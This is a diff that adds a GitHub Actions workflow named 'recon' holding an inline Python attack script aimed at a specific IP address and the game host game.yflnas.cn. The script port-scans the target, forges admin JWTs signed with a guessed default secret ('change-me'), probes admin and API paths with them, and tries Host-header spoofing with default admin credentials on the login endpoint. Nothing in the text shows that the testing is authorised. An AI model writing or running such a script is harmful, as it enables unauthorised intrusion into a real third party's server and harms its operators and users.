@@ -1,0 +1,78 @@
+name: recon
+
+on:
+  workflow_dispatch:
+    inputs:
+      target:
+        default: "34.92.105.115"
+
+jobs:
+  recon:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: probe
+        env:
+          TARGET: ${{ github.event.inputs.target }}
+        run: |
+          python3 - <<'PY'
+          import json, socket, ssl, hmac, hashlib, base64, time
+          T = __import__("os").environ["TARGET"]
+
+          def b64(b): return base64.urlsafe_b64encode(b).rstrip(b"=")
+
+          def jwt(secret, user="admin"):
+              h = b64(json.dumps({"alg":"HS256","typ":"JWT"},separators=(",",":")).encode())
+              p = b64(json.dumps({"username":user,"exp":int(time.time())+3600},separators=(",",":")).encode())
+              m = h + b"." + p
+              return (m + b"." + b64(hmac.new(secret.encode(), m, hashlib.sha256).digest())).decode()
+
+          def raw(host, port, tls, request, timeout=8):
+              s = socket.create_connection((T, port), timeout=timeout)
+              if tls:
+                  c = ssl.create_default_context(); c.check_hostname=False; c.verify_mode=ssl.CERT_NONE
+                  s = c.wrap_socket(s, server_hostname=host)
+              s.sendall(request.encode())
+              d = b""
+              while True:
+                  x = s.recv(8192)
+                  if not x: break
+                  d += x
+                  if len(d) > 20000: break
+              s.close()
+              return d
+
+          print("=== PORTS ===")
+          for p in (80,443,8080,8443,9401,7515,9503,9341,8081,3000):
+              t0=time.time()
+              try:
+                  socket.create_connection((T,p),timeout=4).close()
+                  print("port %-5d OPEN  %.0fms" % (p,(time.time()-t0)*1000))
+              except Exception as e:
+                  print("port %-5d closed" % p)
+
+          tok = jwt("change-me")
+          paths = ["/", "/admin/", "/api/login", "/api/me", "/api/dashboard", "/api/players",
+                   "/.well-known/rf4-join.json", "/presence", "/api/about", "/api/tunables"]
+          print("=== HTTP (game host) ===")
+          for path in paths:
+              req = "GET %s HTTP/1.1\r\nHost: game.yflnas.cn\r\nUser-Agent: rf4\r\nAuthorization: Bearer %s\r\nConnection: close\r\n\r\n" % (path, tok)
+              try:
+                  d = raw("game.yflnas.cn", 443, True, req)
+                  line = d.split(b"\r\n")[0].decode()
+                  body = d.split(b"\r\n\r\n",1)[-1][:120]
+                  print("%-26s %-24s %s" % (path, line, body))
+              except Exception as e:
+                  print("%-26s ERR %s" % (path, str(e)[:50]))
+
+          print("=== HOST HEADER VARIANTS on /api/login ===")
+          for host in ("127.0.0.1", "localhost", "admin.yflnas.cn"):
+              body = json.dumps({"username":"admin","password":"admin123"})
+              req = ("POST /api/login HTTP/1.1\r\nHost: %s\r\nContent-Type: application/json\r\n"
+                     "Content-Length: %d\r\nConnection: close\r\n\r\n%s") % (host, len(body), body)
+              try:
+                  d = raw("game.yflnas.cn", 443, True, req)
+                  print("%-18s %-24s %s" % (host, d.split(b"\r\n")[0].decode(), d.split(b"\r\n\r\n",1)[-1][:100]))
+              except Exception as e:
+                  print("%-18s ERR %s" % (host, str(e)[:50]))
+          PY
